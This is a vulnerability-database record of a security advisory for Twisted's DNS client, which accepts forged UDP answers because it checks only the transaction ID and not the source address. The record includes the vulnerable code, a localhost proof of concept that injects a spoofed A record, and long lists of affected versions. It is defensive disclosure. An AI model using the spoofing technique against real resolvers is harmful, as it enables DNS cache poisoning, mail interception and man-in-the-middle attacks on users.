@@ -1,0 +1,280 @@
+advisory_id: GHSA-jj36-9pvh-vj5r
+datasource_id: github_osv/GHSA-jj36-9pvh-vj5r
+datasource_url: https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/10/GHSA-jj36-9pvh-vj5r/GHSA-jj36-9pvh-vj5r.json
+aliases:
+  - CVE-2026-83813
+summary: |
+  Twisted: DNS Response Spoofing in twisted.names Due to Missing Source Address Validation
+  ### Summary
+
+  `twisted.names.dns.DNSDatagramProtocol`, the UDP transport used by twisted's DNS client (`twisted.names.client.Resolver`, `createResolver`, and anything built on it, including MX lookups in `twisted.mail`), accepts a DNS response for a pending query solely on the basis of the 16-bit transaction ID matching. It never checks that the response actually originated from the server the query was sent to. Any host that can deliver a UDP packet to the resolver's listening port with the correct transaction ID can inject a forged answer, independent of the real server's address. This is a materially weaker defense than standard DNS resolver practice (transaction ID plus source-address validation, typically also source-port rotation), and enables off-path DNS response spoofing / cache poisoning.
+
+  ### Details
+
+  `DNSDatagramProtocol.datagramReceived` (`src/twisted/names/dns.py`, line 3350) is:
+
+  ```python
+  def datagramReceived(self, data, addr):
+      """
+      Read a datagram, extract the message in it and trigger the associated
+      Deferred.
+      """
+      m = Message()
+      try:
+          m.fromStr(data)
+      except EOFError:
+          ...
+      except ValueError as ex:
+          ...
+      except BaseException:
+          ...
+
+      if m.id in self.liveMessages:
+          d, canceller = self.liveMessages[m.id]
+          del self.liveMessages[m.id]
+          canceller.cancel()
+          try:
+              d.callback(m)
+          except BaseException:
+              log.err()
+      else:
+          if m.id not in self.resends:
+              self.controller.messageReceived(m, self, addr)
+  ```
+
+  The `addr` parameter, the UDP source address of the datagram, is accepted but never compared against the address the corresponding query was sent to. The only check is `m.id in self.liveMessages`, and `liveMessages` is keyed purely by the transaction ID chosen in `DNSMixin.pickID()`. The listening socket is a plain `listenUDP(0, self, maxPacketSize=512)` (line 3348), not connected to the queried server, so the kernel does not filter by source address either; any host can deliver a UDP datagram to this socket.
+
+  The transaction ID itself is generated with `secureRandom` (`randomSource()`, line 174), so it is not predictable, but at 16 bits it is a 1-in-65536 space per attempt. `twisted.names.client.Resolver`, the standard, documented DNS client, mitigates brute-force guessing of that space by creating a brand-new `DNSDatagramProtocol` bound to a fresh, independently random source port (`_connectedProtocol()`, `src/twisted/names/client.py` line 206, using `dns.randomSource()`) for every individual query, and tearing the socket down once the query completes (`_query()`, line 253). This gives an off-path attacker roughly 32 bits of combined entropy (port and transaction ID) to guess per query issued through the standard client, not just the 16 bits of the transaction ID alone.
+
+  The missing source-address check is still a real gap for two reasons. First, it removes a defense-in-depth backstop that DNS resolver best practice (RFC 5452) treats as independent from port and ID randomization; an attacker who is on-path, shares a broadcast domain or NAT with the resolver or the real DNS server, or is otherwise able to observe or narrow the ephemeral port faces no additional barrier at all, since source-address validation is exactly the check that would stop them. Second, `DNSDatagramProtocol` is itself a public, documented class; code that constructs one directly and issues more than one query against the same instance, rather than going through `client.Resolver`'s per-query protocol and port cycling, reuses the same source port for every query after the first, so guessing the 16-bit transaction ID alone is sufficient from that point on.
+
+  `twisted.names.client.Resolver` uses this same `DNSDatagramProtocol` class for every UDP query it issues, so every consumer of the standard twisted DNS client, including `twisted.mail`'s MX resolution, is subject to the same unauthenticated accept logic in `datagramReceived`, moderated by the per-query port rotation described above.
+
+  ### PoC
+
+  ```python
+  import socket
+  from twisted.internet import reactor
+  from twisted.names import dns
+
+  class CapturingController:
+      def messageReceived(self, message, protocol, address):
+          pass
+
+  def main():
+      resolverProto = dns.DNSDatagramProtocol(CapturingController())
+      resolverProto.startListening()
+
+      real_server = ("203.0.113.1", 53)  # RFC 5737 TEST-NET-1, never answers
+      query = dns.Query(b"victim.example.com", dns.A, dns.IN)
+      d = resolverProto.query(real_server, [query], timeout=5)
+
+      stolen_id = next(iter(resolverProto.liveMessages))
+      resolver_port = resolverProto.transport.getHost().port
+
+      forged = dns.Message(stolen_id, answer=1)
+      forged.queries = [query]
+      forged.answers = [
+          dns.RRHeader(name=b"victim.example.com", type=dns.A, cls=dns.IN, ttl=60,
+                       payload=dns.Record_A(address="6.6.6.6"))
+      ]
+
+      attacker_sock = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+      attacker_sock.bind(("127.0.0.1", 0))  # unrelated to real_server
+      attacker_sock.sendto(forged.toStr(), ("127.0.0.1", resolver_port))
+
+      def onResult(message):
+          print("Resolver ACCEPTED forged response as the answer to its query to", real_server)
+          print("Spoofed A record:", message.answers[0].payload.dottedQuad())
+          reactor.stop()
+
+      d.addCallback(onResult)
+
+  reactor.callWhenRunning(main)
+  reactor.run()
+  ```
+
+  Output:
+
+  ```
+  Resolver listening on 127.0.0.1:54997, queried ('203.0.113.1', 53), id=6995
+  Forged response sent from ('127.0.0.1', 53644) (NOT ('203.0.113.1', 53))
+  Resolver ACCEPTED forged response as the answer to its query to ('203.0.113.1', 53)
+  Spoofed A record: 6.6.6.6
+  ```
+
+  The query was sent to `203.0.113.1:53`, an address reserved by RFC 5737 for documentation and testing that will never respond. The forged response was sent from an unrelated local UDP socket bound to a different, unrelated port. The resolver accepted it as the legitimate answer purely because the transaction ID matched, proving the response's source address plays no role in validation.
+  ### Impact
+
+  Any application resolving hostnames through `twisted.names` can have DNS answers forged by a network party able to deliver a UDP packet to the resolver's listening port with the correct transaction ID, and, for the standard `client.Resolver` path, the correct ephemeral source port too. An on-path attacker, or one sharing a broadcast domain or NAT with the resolver or the real DNS server, faces no meaningful barrier at all, since source-address validation is exactly the check that would stop them and it is absent. An off-path attacker targeting the standard `client.Resolver` API must win a roughly 32-bit combined guess (port and transaction ID) within the query timeout window; the same attacker targeting code that uses the public `DNSDatagramProtocol` class directly across multiple queries on one instance, a supported usage pattern, faces only the 16-bit transaction ID space per query after the first. A successful forgery lets an attacker redirect hostname resolution to an address of their choosing, enabling mail interception (spoofed MX/A records), SSRF, or man-in-the-middle positioning against anything that trusts the resolved address.
+impacted_packages:
+  - purl: pkg:pypi/twisted
+    affected_versions: vers:pypi/<=26.4.0
+    fixed_versions: vers:pypi/26.10.0rc1
+    affected_packages:
+      - pkg:pypi/twisted@1.0.1
+      - pkg:pypi/twisted@1.0.3
+      - pkg:pypi/twisted@1.0.4
+      - pkg:pypi/twisted@1.0.5
+      - pkg:pypi/twisted@1.0.6
+      - pkg:pypi/twisted@1.0.7
+      - pkg:pypi/twisted@1.1.0
+      - pkg:pypi/twisted@1.1.1
+      - pkg:pypi/twisted@1.2.0
+      - pkg:pypi/twisted@2.1.0
+      - pkg:pypi/twisted@2.4.0
+      - pkg:pypi/twisted@2.5.0
+      - pkg:pypi/twisted@8.0.0
+      - pkg:pypi/twisted@8.0.1
+      - pkg:pypi/twisted@8.1.0
+      - pkg:pypi/twisted@8.2.0
+      - pkg:pypi/twisted@9.0.0
+      - pkg:pypi/twisted@10.0.0
+      - pkg:pypi/twisted@10.1.0
+      - pkg:pypi/twisted@10.2.0
+      - pkg:pypi/twisted@11.0.0
+      - pkg:pypi/twisted@11.1.0
+      - pkg:pypi/twisted@12.0.0
+      - pkg:pypi/twisted@12.1.0
+      - pkg:pypi/twisted@12.2.0
+      - pkg:pypi/twisted@12.3.0
+      - pkg:pypi/twisted@13.0.0
+      - pkg:pypi/twisted@13.1.0
+      - pkg:pypi/twisted@13.2.0
+      - pkg:pypi/twisted@14.0.0
+      - pkg:pypi/twisted@14.0.1
+      - pkg:pypi/twisted@14.0.2
+      - pkg:pypi/twisted@15.0.0
+      - pkg:pypi/twisted@15.1.0
+      - pkg:pypi/twisted@15.2.0
+      - pkg:pypi/twisted@15.2.1
+      - pkg:pypi/twisted@15.3.0
+      - pkg:pypi/twisted@15.4.0
+      - pkg:pypi/twisted@15.5.0
+      - pkg:pypi/twisted@16.0.0
+      - pkg:pypi/twisted@16.1.0
+      - pkg:pypi/twisted@16.1.1
+      - pkg:pypi/twisted@16.2.0
+      - pkg:pypi/twisted@16.3.0
+      - pkg:pypi/twisted@16.3.1
+      - pkg:pypi/twisted@16.3.2
+      - pkg:pypi/twisted@16.4.0
+      - pkg:pypi/twisted@16.4.1
+      - pkg:pypi/twisted@16.5.0rc1
+      - pkg:pypi/twisted@16.5.0rc2
+      - pkg:pypi/twisted@16.5.0
+      - pkg:pypi/twisted@16.6.0rc1
+      - pkg:pypi/twisted@16.6.0
+      - pkg:pypi/twisted@16.7.0rc1
+      - pkg:pypi/twisted@16.7.0rc2
+      - pkg:pypi/twisted@17.1.0rc1
+      - pkg:pypi/twisted@17.1.0
+      - pkg:pypi/twisted@17.5.0
+      - pkg:pypi/twisted@17.9.0rc1
+      - pkg:pypi/twisted@17.9.0
+      - pkg:pypi/twisted@18.4.0rc1
+      - pkg:pypi/twisted@18.4.0
+      - pkg:pypi/twisted@18.7.0rc1
+      - pkg:pypi/twisted@18.7.0rc2
+      - pkg:pypi/twisted@18.7.0
+      - pkg:pypi/twisted@18.9.0rc1
+      - pkg:pypi/twisted@18.9.0
+      - pkg:pypi/twisted@19.2.0rc1
+      - pkg:pypi/twisted@19.2.0rc2
+      - pkg:pypi/twisted@19.2.0
+      - pkg:pypi/twisted@19.2.1
+      - pkg:pypi/twisted@19.7.0rc1
+      - pkg:pypi/twisted@19.7.0
+      - pkg:pypi/twisted@19.10.0rc1
+      - pkg:pypi/twisted@19.10.0
+      - pkg:pypi/twisted@20.3.0rc1
+      - pkg:pypi/twisted@20.3.0
+      - pkg:pypi/twisted@21.2.0rc1
+      - pkg:pypi/twisted@21.2.0
+      - pkg:pypi/twisted@21.7.0rc1
+      - pkg:pypi/twisted@21.7.0rc2
+      - pkg:pypi/twisted@21.7.0rc3
+      - pkg:pypi/twisted@21.7.0
+      - pkg:pypi/twisted@22.1.0rc1
+      - pkg:pypi/twisted@22.1.0
+      - pkg:pypi/twisted@22.2.0rc1
+      - pkg:pypi/twisted@22.2.0
+      - pkg:pypi/twisted@22.4.0rc1
+      - pkg:pypi/twisted@22.4.0
+      - pkg:pypi/twisted@22.8.0rc1
+      - pkg:pypi/twisted@22.8.0
+      - pkg:pypi/twisted@22.10.0rc1
+      - pkg:pypi/twisted@22.10.0
+      - pkg:pypi/twisted@23.8.0rc1
+      - pkg:pypi/twisted@23.8.0
+      - pkg:pypi/twisted@23.10.0rc1
+      - pkg:pypi/twisted@23.10.0
+      - pkg:pypi/twisted@24.2.0rc1
+      - pkg:pypi/twisted@24.3.0
+      - pkg:pypi/twisted@24.7.0rc1
+      - pkg:pypi/twisted@24.7.0rc2
+      - pkg:pypi/twisted@24.7.0
+      - pkg:pypi/twisted@24.10.0rc1
+      - pkg:pypi/twisted@24.10.0
+      - pkg:pypi/twisted@24.11.0rc1
+      - pkg:pypi/twisted@24.11.0rc2
+      - pkg:pypi/twisted@24.11.0
+      - pkg:pypi/twisted@25.5.0rc1
+      - pkg:pypi/twisted@25.5.0
+      - pkg:pypi/twisted@26.4.0rc2
+      - pkg:pypi/twisted@26.4.0
+    fixed_packages:
+      - pkg:pypi/twisted@26.10.0rc1
+    fixed_in_commits: []
+    introduced_in_commits: []
+  - purl: pkg:github/twisted/twisted
+    affected_versions:
+    fixed_versions:
+    affected_packages: []
+    fixed_packages: []
+    fixed_in_commits:
+      - vcs_url: https://github.com/twisted/twisted
+        commit: b53e1c3477c209b5609a1c74cf9e48373b5879ac
+        patch_text:
+    introduced_in_commits: []
+severities:
+  - score: '3.1'
+    scoring_system: cvssv3.1
+    scoring_elements: CVSS:3.1/AV:A/AC:H/PR:N/UI:N/S:U/C:N/I:L/A:N
+    published_at:
+    url: https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/10/GHSA-jj36-9pvh-vj5r/GHSA-jj36-9pvh-vj5r.json
+  - score: LOW
+    scoring_system: generic_textual
+    scoring_elements:
+    published_at:
+    url:
+weaknesses:
+  - CWE-346
+references:
+  - url: https://github.com/twisted/twisted
+    reference_type:
+    reference_id:
+  - url: https://github.com/twisted/twisted/commit/b53e1c3477c209b5609a1c74cf9e48373b5879ac
+    reference_type:
+    reference_id:
+  - url: https://github.com/twisted/twisted/pull/12700
+    reference_type:
+    reference_id:
+  - url: https://github.com/twisted/twisted/releases/tag/twisted-26.10.0rc1
+    reference_type:
+    reference_id:
+  - url: https://github.com/twisted/twisted/security/advisories/GHSA-jj36-9pvh-vj5r
+    reference_type:
+    reference_id:
+  - url: https://nvd.nist.gov/vuln/detail/CVE-2026-83813
+    reference_type:
+    reference_id:
+exploits: []
+status: Published
+date_published: '2026-10-27 14:45:29+00:00'
+computed_metrics:
+  precedence: 200
+  is_curation: no
+  exploitability: '0.5'
+  weighted_severity: '2.8'
+  risk_score: '1.4'
